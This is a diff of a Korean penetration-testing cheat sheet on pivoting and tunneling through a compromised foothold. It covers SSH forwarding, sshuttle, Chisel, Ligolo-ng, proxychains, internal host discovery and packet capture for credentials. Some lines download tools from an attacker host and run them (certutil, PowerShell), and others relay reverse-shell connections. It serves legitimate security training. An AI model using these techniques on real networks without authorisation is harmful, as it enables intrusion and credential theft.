@@ -1,536 +1,424 @@
 # Pivoting And Tunneling
 
-# 피버팅 & 터널링
+# 피벗팅 & 터널링
 
-내부망 첫 발판 머신을 장악한 뒤 그 머신을 통해 더 깊은 네트워크에 접근하는 방법이다. 칼리에서 직접 접근할 수 없는 내부 서브넷을 대상으로 공격할 때 필수적이다.
-
----
-
-## 피벗팅(Pivoting) vs 횡이동(Lateral Movement)
-
-이 둘은 실무에서 종종 섞어 쓰이지만, 정확히는 다른 층위의 문제다.
-
-- 피벗팅 = 네트워크 도달성(라우팅) 문제. 발판 머신을 경유해서, 칼리가 원래 도달 못 하던 대역에 패킷을 보낼 수 있게 만드는 것. SSH 터널/sshuttle/Chisel/Ligolo-ng 전부 이 문제를 푸는 도구다. 한 번 뚫으면 그 대역 전체(/23, /24 등)에 도달 가능해진다.
-- 횡이동 = 인증/취약점 문제. 같은 대역 안에 있는 개별 호스트 하나하나를 실제로 침해하는 것. 크리덴셜 재사용, 서비스 취약점 익스플로잇, Pass-the-Hash 등이 여기 해당한다. 피벗팅이 됐다고 그 대역 안의 모든 호스트가 자동으로 뚫리는 게 아니다 — 호스트마다 별도로 인증/익스플로잇 경로를 찾아야 한다.
-
-흔한 착각: "피벗팅했으니 내부망 호스트들이 다 보인다"와 "그 호스트들을 실제로 장악했다"를 혼동하는 것. 전자는 네트워크 계층, 후자는 애플리케이션/인증 계층 이야기다. 같은 서브넷(예: 172.16.8.0/23) 안에 발판 머신과 새로 공략할 타겟이 같이 있는 게 정상이며, 서브넷이 같다고 이상한 게 아니다.
+내 컴퓨터에서 직접 접근할 수 없는 내부 서비스에 발판 머신을 경유해 접속하는 방법을 정리한다. 먼저 **어느 머신에서 연결을 시작하는지**, **발판에서 어느 주소까지 닿는지**, **어떤 프로토콜을 전달해야 하는지** 확인한다.
 
 ---
 
-## 같은 IP = 같은 컴퓨터, 그리고 sshuttle(outbound) vs 리버스쉘 리스너(inbound)는 방향이 반대
+## 개념: 피벗팅과 횡이동
 
-한 IP에서 여러 서비스(웹앱, DB, SMB 등)가 동시에 응답하면 그 서비스들은 전부 같은 물리적/논리적 컴퓨터 위에서 돌고 있는 것이다. 웹앱 관리자 패널의 파일 업로드 기능으로 넣은 파일은, 그 웹앱이 실행되고 있는 바로 그 컴퓨터의 디스크에 저장된다 — 즉 그 컴퓨터에서 얻은 쉬이 접근하는 파일시스템과 같은 공간이다.
+- 피벗팅(Pivoting): 발판을 경유해 원래 닿지 않던 네트워크 또는 서비스로 접속 경로를 만든다.
+- 횡이동(Lateral Movement): 다른 호스트에 인증하거나 취약점을 이용해 그 호스트의 권한을 얻는다.
 
-sshuttle/SSH 터널은 **칼리 → 내부망**으로 나가는 트래픽만 뜻어준다. 리버스쉘(적이 먼저 연결해오는 셔드)는 **내부망 → 칼리** 방향이라, sshuttle이 뜻어줌 없이 대상이 우리(칼리)로 직접 연결할 수 있어야 한다. 대상이 내부망에만 갇훈 경우 칼리로 나가는 경로 자체가 없으므로, 리스너를 **발판 머신**(대상이 실제로 도달 가능한 유일한 지점)에 여려야 한다. 첩단하려면 발판 머신에서 다시 리스너를 켜야 한다.
+경로가 만들어져도 내부 대역의 모든 호스트와 포트에 접근 가능한 것은 아니다. SSH `-L`은 지정한 서비스, SOCKS 터널은 프록시를 사용하는 프로그램의 연결을 전달한다. 접근 범위는 발판의 라우팅과 방화벽에도 좌우된다.
+
+### 연결 방향부터 구분
+
+```text
+내 컴퓨터 → 발판 → 내부 서비스       # 내부 웹·SMB·SSH 등에 접속
+내부 호스트 → 발판 또는 내 컴퓨터   # 리버스 셸처럼 내부에서 먼저 연결
+```
+
+SSH `-L`·`-D`와 sshuttle은 주로 **내가 시작하는 연결**에 사용한다. 이 경로만 만들었다고 내부 호스트가 내 리스너로 시작하는 연결까지 자동으로 전달되지는 않는다. 리버스 연결은 내부 호스트가 도달할 수 있는 리스너 주소를 확인하고, 필요하면 SSH `-R`이나 발판의 전달용 리스너를 구성한다.
+
+같은 IP에서 웹·DB·SMB가 응답해도 같은 백엔드 컴퓨터라고 단정하지 않는다. 프록시, 컨테이너, 가상 호스트 또는 공유 저장소가 있을 수 있다. 업로드한 파일의 위치와 실제 셸이 실행된 머신은 응답과 파일 경로로 확인한다.
 
 ---
 
 ## 상황 파악
 
 ```bash
-# 발판 머신에서 내부 인터페이스 확인
-ip a
-ifconfig
+# 발판에서 인터페이스와 라우트 확인
+ip -br a
 ip route
-route
+ifconfig                    # ip 명령이 없을 때
 
-# 내부망 연결 확인
-arp -a
+# 이미 알려진 내부 이름과 최근 통신한 이웃 확인
 cat /etc/hosts
+ip neigh
+arp -a
+```
 
-# 내부망 호스트 스캔 (발판 머신에서)
+인터페이스 이름이나 사설 IP라는 이유만으로 내부망을 확정하지 않는다. 접속에 사용한 주소, 라우팅 테이블, 실습 범위를 함께 본다. `docker0`은 Docker 브리지일 수 있으며, 내부 대상망과 별개일 수 있다.
+
+### 사설 IP 대역 (RFC 1918)
+
+```text
+10.0.0.0/8      10.0.0.0    ~ 10.255.255.255
+172.16.0.0/12   172.16.0.0  ~ 172.31.255.255
+192.168.0.0/16  192.168.0.0 ~ 192.168.255.255
+```
+
+`172.x.x.x` 전체가 사설망은 아니다. 사설 주소라도 그것이 곧 공격 범위라는 뜻은 아니므로 주어진 스코프와 대조한다.
+
+### 내부 호스트 발견
+
+```bash
+# 발판에서 먼저 좁은 대역 확인 — 실제 대상 CIDR로 수정
+nmap -sn <내부대역>/24
+fping -a -g <내부대역>/24 2>/dev/null
+
+# 발견 스캔에 안 나와도 서비스가 열려 있을 수 있음
+nmap -Pn -sT -p 22,80,443,445,3389 <내부IP>
+
+# nmap/fping이 없을 때 — 예시 대역 수정
 for i in $(seq 1 254); do
   (ping -c 1 -W 1 192.168.1.$i &>/dev/null && echo "192.168.1.$i") &
-done; wait  # ← IP 대역 수정
+done; wait
 ```
 
-### 사설 IP 대역 판별 (RFC 1918)
-
-```jsx
-10.0.0.0/8        10.0.0.0   ~ 10.255.255.255
-172.16.0.0/12     172.16.0.0 ~ 172.31.255.255   ← 172.x 전체가 아니라 두번째 옥텟이 16~31일 때만 사설
-192.168.0.0/16    192.168.0.0 ~ 192.168.255.255
-```
-
-이 세 대역 밖의 IP(예: 172.32.x.x, 172.15.x.x)는 사설이 아니라 공인 IP다.
-
-인터페이스가 "이미 아는 망"인지 "새로 발견한 내부망"인지 구분하는 기준은 이름 순서(eth0, eth1...)가 아니라, 그 IP를 내가 이미 접속에 썼는지 여부다. `ip a`에 나온 IP 중 처음 SSH로 접속할 때 쓴 IP와 같은 인터페이스는 이미 아는 망, 나머지 낯선 사설 IP가 새로 뚫어야 할 내부망 후보다. `docker0`/`br-*`/`veth*`처럼 이름 자체가 컨테이너 네트워크임을 알려주는 경우도 있다 (아래 "RCE 확보 직후" 섹션 참고).
-
-### Host Discovery 방법 모음
-
-라우팅 테이블(`ip route`)에 `/16`처럼 넓은 대역이 잡혀 있어도, 실제로 호스트가 존재하는 범위는 훨씬 좁은 경우가 대부분이다. 무작정 `/16` 전체를 스캔하기보다, 이미 아는 IP와 같은 `/24`(256개)부터 시작해서 결과를 보고 필요하면 넓혀가는 게 효율적이다.
+`-sn` 결과에 없다고 오프라인으로 확정하지 않는다. 대상이 발견 패킷에 응답하지 않을 수 있다. 로컬 이더넷에서는 Nmap이 ARP 발견을 사용할 수도 있어 `-sn`을 단순히 ICMP ping과 동일하게 보지 않는다.
 
 ```bash
-# 방법 1 — nmap -sn (있으면 제일 편함)
-nmap -sn 192.168.1.0/24              # 한 서브넷, 빠름
-nmap -sn -T2 192.168.0.0/16          # 전체 대역, 속도 낮춰서 안전하게
-
-# 방법 2 — fping (설치돼 있으면 nmap보다 가벼움)
-fping -a -g 192.168.1.0/24 2>/dev/null
-fping -a -g 192.168.0.0/16 -r 1 -t 500 2>/dev/null   # 재시도/타임아웃 조정으로 부하 최소화
-
-# 방법 3 — bash ping 루프 (nmap/fping 둘 다 없을 때)
-# 한 서브넷, 빠르게
-for i in $(seq 254); do ping -c1 -W1 192.168.1.$i &>/dev/null && echo 192.168.1.$i & done
-
-# 전체 /16, 병렬 개수 제한해서 안전하게 (xargs -P)
-for a in $(seq 0 255); do for b in $(seq 1 254); do echo "192.168.$a.$b"; done; done | \
-xargs -P 50 -I{} sh -c 'ping -c1 -W1 {} &>/dev/null && echo {}'
+# 넓은 /16이 꼭 필요할 때는 동시 실행 수 제한
+for a in $(seq 0 255); do
+  for b in $(seq 1 254); do echo "192.168.$a.$b"; done
+done | xargs -P 50 -I{} sh -c 'ping -c1 -W1 {} &>/dev/null && echo {}'
 ```
 
-`xargs -P`로 병렬 개수를 제한하지 않고 `/16` 전체를 순수 bash `&`로 한 번에 fork하면, 발판 머신 자체에 부하가 걸리거나 관리자가 로그에서 이상 트래픽을 발견할 위험이 있다.
+넓은 대역의 무제한 병렬 스캔은 발판에 부하를 준다. 먼저 알려진 IP 주변이나 주어진 스코프를 확인한다.
 
-### 호스트명 명명규칙으로 정찰 우선순위 판단하기
-
-회사들은 서버 이름을 보통 역할 + 지역/환경 코드 + 번호 조합으로 짓는다. 예: pr<location>dc1, dv<location>ad2, usdc02, prodfrdc3. 흔한 접두어/키워드:
-
-```
-DC, AD          -> 도메인 컨트롤러 (최종 목표, 보통 방어 제일 강함)
-PR, PROD        -> 운영 서버 (방어 강함, 건드리면 위험)
-DEV, DV, TEST   -> 개발/테스트 서버 (보안 허술한 경우가 많음, 우선 공략 대상)
-WEB             -> 웹서버
-SQL, DB         -> 데이터베이스 서버 (크리덴셜/데이터 노다지 가능성)
-FILE, FS        -> 파일 서버 (NFS/SMB 공유 확인 대상)
-```
-
-호스트 발견 직후(nmap -sn 결과 등), 역방향 DNS나 SMB/NetBIOS 이름 조회로 호스트명을 확인해서 이 패턴에 대입해보면, 어디부터 파야할지 우선순위를 빠르게 정할 수 있다. 예: ACADEMY-AEN-DEV01이라는 이름 하나만 보고도 개발 서버라 보안이 허술할 가능성이 높다는 가설을 세우고 먼저 공략 대상으로 삼을 수 있다.
+### 호스트명은 역할의 단서
 
 ```bash
-# 호스트명 확인 (SMB/NetBIOS)
-nxc smb <IP대역>/24 2>/dev/null
+# SMB/NetBIOS 이름과 역방향 DNS 확인
+nxc smb <내부대역>/24 2>/dev/null
 nmblookup -A <IP>
 smbclient -L <IP> -N
-
-# 역방향 DNS
-for ip in $(cat live_hosts.txt); do host $ip; done
+host <IP>
 ```
+
+`DC`, `AD`, `WEB`, `SQL`, `DB`, `FILE`, `FS`, `DEV`, `TEST` 같은 이름은 역할을 추측할 단서다. 이름만으로 실제 서비스나 보안 수준을 확정하지 말고 포트·배너·설정을 확인한다.
 
 ---
 
-## SSH ProxyJump (멀티홉)
+## SSH 포트 포워딩 — 발판에 SSH가 열려 있을 때
 
-SSH 접근 권한이 있을 때 가장 깔끔한 방법이다. 중간 머신을 자동으로 경유해 최종 목적지에 바로 연결한다.
+먼저 발판 SSH 서비스에 접속할 수 있어야 한다. 최종 목적지가 내부 웹사이트라면 그 웹서버에 SSH가 열려 있을 필요는 없다.
 
 ```bash
-# 단일 홉 — Jump 머신을 경유해 Target에 접속
-# -J <jump>: 점프 호스트 지정
-ssh -J <발판IP> <내부IP>  # ← 수정
+# Local (-L): 내 8080 → 발판에서 접근 가능한 내부 웹서비스 80
+ssh -N -L 8080:<내부IP>:80 user@<발판IP>
+# 내 브라우저에서 http://127.0.0.1:8080
 
-# 사용자명 지정
-ssh -J user1@<발판IP> user2@<내부IP>
+# Dynamic (-D): 내 1080에 SOCKS 프록시 생성
+ssh -N -D 1080 user@<발판IP>
+# 브라우저 SOCKS5: 127.0.0.1:1080
+# 또는 proxychains 설정 후 내부 서비스에 접속
 
-# 멀티 홉 (2단계 이상)
-ssh -J <발판1IP>,<발판2IP> <최종내부IP>
+# 키 파일이 필요하면
+ssh -N -i <키파일> -D 1080 user@<발판IP>
+```
 
-# ProxyJump로 포트 포워딩
-ssh -J <발판IP> -L 8080:localhost:80 <내부IP>
-ssh -J <발판IP> -D 1080 <내부IP>    # SOCKS 프록시
+SSH `-R`은 **SSH 서버 쪽에 리스닝 포트**를 만든다. 어느 쪽에서 SSH 클라이언트를 실행했는지에 따라 실제 포트가 열리는 머신이 달라진다. 내부 호스트의 리버스 연결을 전달하려면 리스너의 바인드 주소, SSH 서버의 `GatewayPorts` 설정, 내부 호스트에서 그 주소까지의 도달성을 함께 확인한다.
 
-# ~/.ssh/config 에 등록 (매번 입력 불필요)
+### ProxyJump (`-J`) — 최종 호스트에도 SSH로 로그인할 때
+
+```bash
+# 발판 1개를 거쳐 내부 SSH 서버에 로그인
+ssh -J user1@<발판IP> user2@<내부SSH_IP>
+
+# 발판 2개 이상
+ssh -J user1@<발판1IP>,user2@<발판2IP> user3@<최종SSH_IP>
+
+# 최종 SSH 서버에서만 접근 가능한 서비스가 있을 때
+ssh -J user1@<발판IP> -N -L 8080:127.0.0.1:80 user2@<내부SSH_IP>
+
+# SOCKS 접속도 최종 SSH 서버를 출구로 사용할 때
+ssh -J user1@<발판IP> -N -D 1080 user2@<내부SSH_IP>
+
+# ~/.ssh/config에 자주 쓰는 경로 저장
 # Host pivot
 #   HostName <발판IP>
 #   User user1
 # Host internal
-#   HostName <내부IP>
+#   HostName <내부SSH_IP>
 #   User user2
 #   ProxyJump pivot
-# 이후: ssh internal 만 입력해도 자동 경유
 ```
+
+`-J`는 최종 호스트의 SSH 서비스로 접속한다. 내부 호스트에 SSH가 없고 웹·SMB만 있다면 발판에 `-L` 또는 `-D`를 연결한다. `-J`와 `-L`을 조합할 수도 있지만, 포워딩의 목적지 기준은 최종 SSH 서버다.
 
 ---
 
-## Chisel — HTTP/SOCKS 터널
+## sshuttle — SSH 경유 TCP 라우팅
 
-SSH가 막혀있거나 자격증명이 없을 때 사용한다. HTTP 프로토콜로 방화벽을 우회하고 SOCKS5 프록시를 통해 proxychains으로 내부망에 접근한다.
-
-```bash
-# 설치 (칼리)
-wget https://github.com/jpillora/chisel/releases/latest/download/chisel_linux_amd64.gz
-gzip -d chisel_linux_amd64.gz
-mv chisel_linux_amd64 chisel
-chmod +x chisel
-
-# 사용할 때 버전 일치 필수 (클라이언트 = 서버)
-```
-
-### 기본 SOCKS5 Reverse Tunnel (가장 많이 사용)
+발판에 SSH 접속이 가능하고 원격에 Python이 있을 때 사용한다. 내 컴퓨터에서는 방화벽 규칙을 설정할 권한이 필요하다. 기본 Linux `nat` 방식은 주로 TCP를 전달하며 ICMP ping이나 일반 UDP까지 동일하게 전달하는 VPN으로 생각하면 안 된다.
 
 ```bash
-# 1단계: 칼리 (서버 역할)
-./chisel server -p 8080 --reverse
+# 내부 대역은 실제 스코프로 수정
+sudo sshuttle --dns -r user@<발판IP> <내부대역>/24
 
-# 2단계: 발판 머신 (클라이언트 — HTTP 서버에서 다운로드)
-./chisel client <칼리IP>:8080 R:socks  # ← 수정
-# → 칼리 1080 포트에 SOCKS5 리스너 생성됨
+# SSH 키를 지정해야 할 때
+sudo sshuttle --dns -r user@<발판IP> \
+  --ssh-cmd 'ssh -i <키파일>' <내부대역>/24
 
-# 3단계: /etc/proxychains4.conf 확인
-tail -1 /etc/proxychains4.conf
-# socks5 127.0.0.1 1080 이어야 함
-
-# 4단계: proxychains으로 내부망 접근
-proxychains nmap -sT -Pn -p 22,80,443,445 <내부IP>  # ← 수정
-proxychains nxc smb <내부IP> -u user -p pass
-proxychains evil-winrm -i <내부IP> -u user -p pass
-proxychains ssh user@<내부IP>
+# 이후 별도 터미널에서 확인
+curl http://<내부IP>/
+nmap -sT -Pn -p 80,443 <내부IP>
 ```
 
-### 포트 포워딩 (특정 포트만)
+SSH 접속 주소는 기본적으로 터널 대상에서 자동 제외된다. 라우팅이 꼬이는 경우 `-x <발판IP>`를 검토한다. 내부 DNS가 필요하면 `--dns`를 사용하되 실제 이름이 어디에서 해석되는지 확인한다. `sshuttle`에도 SSH 접속 권한이 필요하다.
+
+---
+
+## Chisel — SSH를 사용할 수 없을 때의 터널
+
+발판에서 내 머신의 Chisel 서버로 연결할 수 있고 양쪽에서 실행 파일을 사용할 수 있을 때 후보가 된다. 릴리스 파일명에는 버전이 포함되므로 고정된 `latest/download/chisel_linux_amd64.gz` 주소를 쓰지 않는다.
+
+설치: https://github.com/jpillora/chisel/releases/latest 에서 양쪽 OS·아키텍처에 맞는 자산을 받는다. 압축을 풀고 `file`과 `./chisel --version`으로 확인한다. 양쪽은 호환되는 버전을 사용한다.
+
+### Reverse SOCKS5 — 내부망의 여러 TCP 서비스
 
 ```bash
-# 발판 머신의 특정 포트를 칼리 로컬로 포워딩
-# 칼리 서버
-./chisel server -p 8080 --reverse
+# 내 머신: 서버
+./chisel server --reverse --port 8080
 
-# 발판 머신 — 내부 3306을 칼리 로컬 13306으로 포워딩
-./chisel client <칼리IP>:8080 R:13306:127.0.0.1:3306  # ← 수정
-# 이후 칼리에서: mysql -h 127.0.0.1 -P 13306 -u root
+# 발판: 클라이언트
+./chisel client <내IP>:8080 R:socks
 
-# 발판 머신 내부망의 다른 머신 포트 포워딩
-./chisel client <칼리IP>:8080 R:18080:<내부IP>:80   # ← 수정
-# 이후 칼리에서: curl http://127.0.0.1:18080
+# 내 머신: 127.0.0.1:1080에 SOCKS5 리스너가 생겼는지 확인
+ss -lnt | grep 1080
 ```
 
-### Windows 대상 (PowerShell 다운로드)
+`R:socks`의 SOCKS 리스너는 Chisel **서버 쪽**에 생기고, 목적지 접속은 **클라이언트인 발판 쪽**에서 나간다. 서버에 `--reverse`가 필요하다.
+
+### Reverse 포트 포워딩 — 특정 서비스 하나
+
+```bash
+# 내 머신: 서버
+./chisel server --reverse --port 8080
+
+# 발판의 로컬 3306 → 내 머신의 13306
+./chisel client <내IP>:8080 R:13306:127.0.0.1:3306
+
+# 발판에서 접근 가능한 다른 내부 호스트의 80 → 내 머신의 18080
+./chisel client <내IP>:8080 R:18080:<내부IP>:80
+
+# 내 머신에서 접속 확인
+curl http://127.0.0.1:18080/
+```
+
+Windows 발판이라면 Windows 자산을 받아 같은 `client` 명령을 실행한다.
 
 ```powershell
-# Windows용 chisel 다운로드
-powershell -c "(New-Object System.Net.WebClient).DownloadFile('http://<칼리IP>/chisel.exe','C:\Temp\chisel.exe')"
-
-# SOCKS reverse
-C:\Temp\chisel.exe client <칼리IP>:8080 R:socks
+# Windows 발판 — chisel.exe를 받은 뒤
+.\chisel.exe client <내IP>:8080 R:socks
 ```
+
+파일 다운로드 방식은 [Linux → Windows 파일 전송](https://github.com/jaejun835/Cheat_Sheet/blob/main/common/file-transfer/linux-to-windows.md)을 참고한다.
 
 ---
 
-## Ligolo-ng — TUN 인터페이스 기반 (OSCP 권장)
+## Ligolo-ng — TUN 인터페이스로 내부망 접근
 
-proxychains 없이 일반 명령어를 그대로 사용할 수 있어 실전에서 가장 편하다. TUN 인터페이스를 만들어 내부망을 직접 라우팅한다.
+내 머신에 TUN 인터페이스를 만들고 발판의 agent가 proxy에 연결한다. 내 머신에서는 네트워크 인터페이스를 생성할 권한이 필요하지만, agent 측은 일반 사용자로 실행할 수 있다. SOCKS 설정 없이 내부 주소로 도구를 사용할 수 있다.
 
-```bash
-# 설치 (칼리)
-wget https://github.com/nicocha30/ligolo-ng/releases/latest/download/proxy_linux_amd64.tar.gz
-tar -xzf proxy_linux_amd64.tar.gz
-mv proxy /opt/ligolo-proxy
-chmod +x /opt/ligolo-proxy
-
-# 에이전트 (발판 머신용 — 발판 머신 OS에 맞게 다운로드)
-wget https://github.com/nicocha30/ligolo-ng/releases/latest/download/agent_linux_amd64.tar.gz
-# Windows용: agent_windows_amd64.zip
-```
-
-### Linux 피버팅
+설치: https://github.com/nicocha30/ligolo-ng/releases/latest 에서 `proxy`와 발판 OS에 맞는 `agent` 자산을 각각 받는다. 실제 자산 이름과 버전을 확인하고 압축을 푼다.
 
 ```bash
-# 1단계: 칼리 — TUN 인터페이스 생성
-sudo ip tuntap add user $(whoami) mode tun ligolo
+# 내 머신: TUN 생성 (또는 proxy 콘솔의 interface_create 사용)
+sudo ip tuntap add user "$(whoami)" mode tun ligolo
 sudo ip link set ligolo up
 
-# 2단계: 칼리 — proxy 서버 실행
+# 내 머신: proxy 시작
 ./proxy -selfcert -laddr 0.0.0.0:11601
 
-# 3단계: 발판 머신 — agent 실행
-./agent -connect <칼리IP>:11601 -ignore-cert  # ← 수정
+# 발판: agent 시작
+# selfcert 환경에서는 가능하면 proxy의 certificate_fingerprint 값을 확인해 사용
+./agent -connect <내IP>:11601 -accept-fingerprint <지문>
+# 실습·디버깅 환경에서만: -ignore-cert
 
-# 4단계: 칼리 proxy 콘솔에서
+# proxy 콘솔: 세션 선택 후 내부 인터페이스 확인
 ligolo-ng » session
-# 에이전트 선택
-[Agent : user@pivot] » ifconfig    # 내부 서브넷 확인
-[Agent : user@pivot] » start       # 터널 시작
+[Agent : user@pivot] » ifconfig
+[Agent : user@pivot] » tunnel_start --tun ligolo
 
-# 5단계: 칼리 — 내부 서브넷 라우트 추가
-sudo ip route add 192.168.2.0/24 dev ligolo  # ← 내부 서브넷으로 수정
+# 내 머신: 내부 대역 라우트 추가
+sudo ip route add <내부대역>/24 dev ligolo
 
-# 6단계: 이제 proxychains 없이 직접 접근
-nmap -sV 192.168.2.10              # ← 수정
-nxc smb 192.168.2.0/24
-evil-winrm -i 192.168.2.10 -u user -p pass
+# 내 머신: 접근 확인
+ip route get <내부IP>
+nmap --unprivileged -sT -Pn -p 80,445 <내부IP>
 ```
 
-### Windows 에이전트
+버전에 따라 proxy 콘솔에서 `interface_create`와 `interface_add_route`로 인터페이스·라우트를 관리할 수도 있다. Ligolo-ng가 TUN을 사용해도 원격의 raw SYN 패킷을 그대로 보내는 것은 아니다. SYN 스캔은 agent 측에서 `connect()`로 처리되므로 결과를 확인한다.
 
 ```powershell
-# Windows 발판 머신에서
-certutil -urlcache -split -f http://<칼리IP>/agent.exe C:\Temp\agent.exe
-C:\Temp\agent.exe -connect <칼리IP>:11601 -ignore-cert
+# Windows 발판 — Windows용 agent.exe를 받은 뒤
+.\agent.exe -connect <내IP>:11601 -accept-fingerprint <지문>
 ```
 
-### Ligolo-ng 포트 포워딩 (리스너)
+### agent 측 리스너 — 내부 호스트의 역방향 연결 전달
 
 ```bash
-# 내부망 머신에서 칼리로 리버스 커넥션 받기
-# (내부 머신이 직접 칼리에 연결 못할 때)
+# proxy 콘솔: 발판의 4444로 들어오는 TCP 연결을 내 4444로 전달
+[Agent : user@pivot] » listener_add --addr 0.0.0.0:4444 --to 127.0.0.1:4444 --tcp
 
-# proxy 콘솔에서
-[Agent : user@pivot] » listener_add --addr 0.0.0.0:4444 --to 127.0.0.1:4444
-# → 발판 머신의 4444로 오는 연결을 칼리 4444로 포워딩
+# 확인·중지
+[Agent : user@pivot] » listener_list
+[Agent : user@pivot] » listener_stop <리스너ID>
+```
 
-# 내부 머신에서 리버스 쉘 실행 → 발판 머신 4444로 연결하면 칼리로 도착
+내부 호스트가 발판의 실제 내부 IP와 해당 포트에 도달할 수 있어야 한다. 내 머신에서도 전달 목적지 포트에 맞는 프로그램이 실행 중이어야 한다. Windows 발판은 Windows용 agent를 사용한다.
+
+---
+
+## proxychains 설정과 검증
+
+SSH `-D`나 Chisel `R:socks`로 만든 SOCKS 리스너를 일반 TCP 프로그램에서 사용한다. SSH `-D`는 SOCKS4와 SOCKS5를 지원하며, 아래처럼 SOCKS5로 맞춰 쓰면 된다.
+
+```text
+# /etc/proxychains4.conf — ProxyList 부분
+socks5 127.0.0.1 1080
+```
+
+`strict_chain`은 등록된 프록시가 모두 살아 있어야 하고, `dynamic_chain`은 연결되지 않는 프록시를 건너뛴다. **홉 수가 많아서 `dynamic_chain`을 켜는 것은 아니다.** 프록시가 하나뿐이면 차이가 거의 없다. 내부 도메인을 쓴다면 `proxy_dns`와 대상 측 이름 해석도 확인한다.
+
+```bash
+# 먼저 특정 서비스로 프록시 작동 확인
+proxychains curl http://<내부IP>/
+proxychains ssh user@<내부SSH_IP>
+
+# Nmap은 TCP connect 스캔만 제한적으로 시험하고 결과를 교차 확인
+proxychains nmap -sT -Pn -n -p 80,443 <내부IP>
+```
+
+프록시를 통한 Nmap 결과가 `filtered`로 나오거나 지나치게 느릴 수 있다. ICMP·SYN raw 패킷 스캔은 일반 SOCKS로 전달되지 않는다. Nmap 자체의 `--proxies` 옵션은 포트 스캔 단계에 적용되지 않고 주로 NSE·버전 탐지 단계에 영향을 준다. 포트 결과가 중요하면 발판에서 직접 스캔하거나, 지원 범위를 확인한 TUN 방식과 교차 검증한다.
+
+---
+
+## 발판에서 도구를 직접 실행할 때
+
+프록시 경유 스캔이 불안정하면 발판에서 직접 스캔한다. 일반 사용자도 Nmap의 TCP connect 스캔(`-sT`)을 실행할 수 있다. 도구가 없거나 오래된 환경이라면 전송할 실행 파일의 아키텍처·라이브러리 의존성을 확인한다.
+
+```bash
+# 원래 실행 파일 위치와 의존성 확인
+command -v nmap
+file "$(command -v nmap)"
+ldd "$(command -v nmap)" 2>/dev/null
+
+# 정적 바이너리 후보를 준비했다면 로컬에서 먼저 검사
+file ./nmap
+./nmap --version
+
+# 발판에 SSH가 가능할 때 전송 예시
+scp -i <키파일> ./nmap user@<발판IP>:/tmp/nmap
+
+# 발판에서 실행
+chmod +x /tmp/nmap
+/tmp/nmap -sT -Pn -p 80,443 <내부IP>
+```
+
+정적 바이너리 후보: https://github.com/andrew-d/static-binaries/tree/master/binaries/linux/x86_64 — 오래된 빌드일 수 있으므로 파일 형식과 실행 결과를 확인한다. SSH가 없으면 [파일 전송](https://github.com/jaejun835/Cheat_Sheet/tree/main/common/file-transfer) 문서에서 현재 사용 가능한 경로를 고른다.
+
+### 다운로드 파일이 HTML 또는 오류 응답일 때
+
+```bash
+curl -fL <다운로드URL> -o tool
+file tool
+head -c 80 tool
+```
+
+`429`·`403`·`404` 응답을 실행 파일로 착각하지 않는다. 실패 원인은 URL 변경, 요청 제한, 접근 권한 등 여러 가지다. 원본 저장소의 릴리스 파일명을 다시 확인하거나 저장소 clone을 시도한다. CDN 미러를 사용했다면 원본과 버전·해시를 대조한다.
+
+```bash
+# Git 저장소 전체를 가져올 수 있을 때
+git clone --depth 1 https://github.com/<사용자>/<저장소>.git
+
+# jsDelivr 미러를 사용할 때는 원본 파일과 무결성 대조
+curl -fL 'https://cdn.jsdelivr.net/gh/<사용자>/<저장소>@<ref>/<경로>' -o tool
 ```
 
 ---
 
-## proxychains 설정
+## 발판에서 패시브 트래픽 확인
+
+발판에 내부망 인터페이스가 있고 캡처 권한이 있을 때 해당 인터페이스의 트래픽을 확인할 수 있다. 스위치 환경에서는 **그 발판이 실제로 송수신하거나 볼 수 있는 패킷**만 보이는 경우가 많다. 암호화된 통신의 비밀번호가 평문으로 보이는 것은 아니다.
 
 ```bash
-# /etc/proxychains4.conf 확인
-sudo vim /etc/proxychains4.conf
+# 발판에서 60초간 캡처
+sudo timeout 60 tcpdump -i <내부인터페이스> -nn -s 0 -w /tmp/capture.pcap
 
-# 마지막 줄에 아래 중 하나:
-socks5 127.0.0.1 1080    # chisel SOCKS5
-socks4 127.0.0.1 1080    # dynamic SSH 포워딩
-
-# strict_chain → dynamic_chain으로 변경 (여러 홉 시)
-# strict_chain   → 주석 처리
-# dynamic_chain  → 주석 해제
-
-# proxychains 사용 예시
-proxychains nmap -sT -Pn 192.168.2.0/24    # ICMP 안 되므로 -Pn 필수
-proxychains curl http://192.168.2.10/
-proxychains ssh user@192.168.2.10
-proxychains impacket-psexec admin:'Pass'@192.168.2.10
+# 로컬로 옮긴 뒤 확인 (SSH 전송이 가능할 때)
+scp user@<발판IP>:/tmp/capture.pcap .
+tcpdump -r capture.pcap -nn
+# 상세 분석: Wireshark
 ```
 
-### SSH Dynamic Port Forwarding (단일 홉, 기본형)
+FTP나 암호화되지 않은 HTTP 인증은 평문 자격증명이 보일 수 있다. SMB NTLM은 평문 비밀번호가 아니라 인증 교환 자료가 보일 수 있다. 서버 간 관리 트래픽이나 브로드캐스트만 보이는 경우도 있다.
 
-ProxyJump 없이 그냥 SSH 자격증명 하나로 SOCKS 프록시를 여는 가장 기본적인 형태다.
+---
+
+## 발판이 호스트인지 컨테이너인지 확인
+
+컨테이너 여부와 피벗 가치는 별개의 판단이다. 컨테이너라도 내부 서비스에 연결돼 있으면 발판으로 유용할 수 있다. 인터페이스 이름이나 사설 IP 하나만으로 호스트·컨테이너를 확정하지 않는다.
 
 ```bash
-ssh -D <로컬포트> -i <키파일> user@<발판IP>   # ← 수정
-# 예: ssh -D 8081 -i pivot_key root@10.129.x.x
-# 이 터미널은 프록시로 계속 떠 있어야 하니 그대로 켜둔다
-
-# proxychains 설정 (/etc/proxychains4.conf 마지막 줄)
-socks4 127.0.0.1 <로컬포트>
+# 네트워크와 실행 환경의 단서 모으기
+ip -br a
+ip route
+cat /proc/1/cgroup
+ls -la /.dockerenv 2>/dev/null
+systemd-detect-virt --container 2>/dev/null
 ```
 
-### nmap + proxychains 조합의 구조적 한계
+- `docker0`·`br-*`·`veth*`: 일반적인 Docker 호스트에서 보이는 경우가 많다. 다만 호스트 네트워크를 공유하는 컨테이너도 인터페이스를 볼 수 있어 단독 확정 근거는 아니다.
+- `/.dockerenv`, cgroup 경로: 컨테이너 단서다. 파일이 없거나 cgroup에 `docker`가 안 보여도 다른 런타임·cgroup 설정일 수 있다.
+- `172.17.0.0/16`, `172.18.0.0/16`~`172.31.0.0/16` 등: Docker가 사용할 수 있는 주소지만 일반 내부망도 같은 사설 대역을 쓸 수 있다.
+- `192.168.122.0/24`: libvirt 기본 가상 네트워크일 수 있다. 역시 IP만으로 판단하지 않는다.
 
